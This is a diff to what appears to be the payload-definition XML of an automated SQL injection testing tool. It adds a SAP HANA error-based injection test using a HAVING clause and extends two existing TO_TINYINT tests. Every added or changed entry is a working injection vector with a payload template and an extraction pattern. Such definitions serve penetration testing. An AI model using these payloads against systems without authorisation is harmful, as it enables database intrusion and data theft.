@@ -1294,7 +1294,7 @@
         <stype>2</stype>
         <level>3</level>
         <risk>1</risk>
-        <clause>1</clause>
+        <clause>1,9</clause>
         <where>1</where>
         <!-- Note: TO_TINYINT() is one of the few conversions whose (run-time) error message contains the value itself (e.g. TO_INT() gives only 'SQL Error') -->
         <vector>AND [RANDNUM]=TO_TINYINT('[DELIMITER_START]'||REPLACE(([QUERY]),CHAR(92),'[BACKSLASH_REPLACE]')||'[DELIMITER_STOP]')</vector>
@@ -1314,7 +1314,7 @@
         <stype>2</stype>
         <level>4</level>
         <risk>3</risk>
-        <clause>1</clause>
+        <clause>1,9</clause>
         <where>2</where>
         <vector>OR [RANDNUM]=TO_TINYINT('[DELIMITER_START]'||REPLACE(([QUERY]),CHAR(92),'[BACKSLASH_REPLACE]')||'[DELIMITER_STOP]')</vector>
         <request>
@@ -1970,6 +1970,25 @@
         <vector>,TO_TINYINT('[DELIMITER_START]'||REPLACE(([QUERY]),CHAR(92),'[BACKSLASH_REPLACE]')||'[DELIMITER_STOP]')</vector>
         <request>
             <payload>,TO_TINYINT('[DELIMITER_START]'||(SELECT (CASE WHEN ([RANDNUM]=[RANDNUM]) THEN '1' ELSE '0' END) FROM DUMMY)||'[DELIMITER_STOP]')</payload>
+        </request>
+        <response>
+            <grep>[DELIMITER_START](?P&lt;result&gt;.*?)[DELIMITER_STOP]</grep>
+        </response>
+        <details>
+            <dbms>SAP HANA</dbms>
+        </details>
+    </test>
+
+    <test>
+        <title>SAP HANA error-based - GROUP BY clause (TO_TINYINT)</title>
+        <stype>2</stype>
+        <level>5</level>
+        <risk>1</risk>
+        <clause>2</clause>
+        <where>1</where>
+        <vector>HAVING [RANDNUM]=TO_TINYINT('[DELIMITER_START]'||REPLACE(([QUERY]),CHAR(92),'[BACKSLASH_REPLACE]')||'[DELIMITER_STOP]')</vector>
+        <request>
+            <payload>HAVING [RANDNUM]=TO_TINYINT('[DELIMITER_START]'||(SELECT (CASE WHEN ([RANDNUM]=[RANDNUM]) THEN '1' ELSE '0' END) FROM DUMMY)||'[DELIMITER_STOP]')</payload>
         </request>
         <response>
             <grep>[DELIMITER_START](?P&lt;result&gt;.*?)[DELIMITER_STOP]</grep>
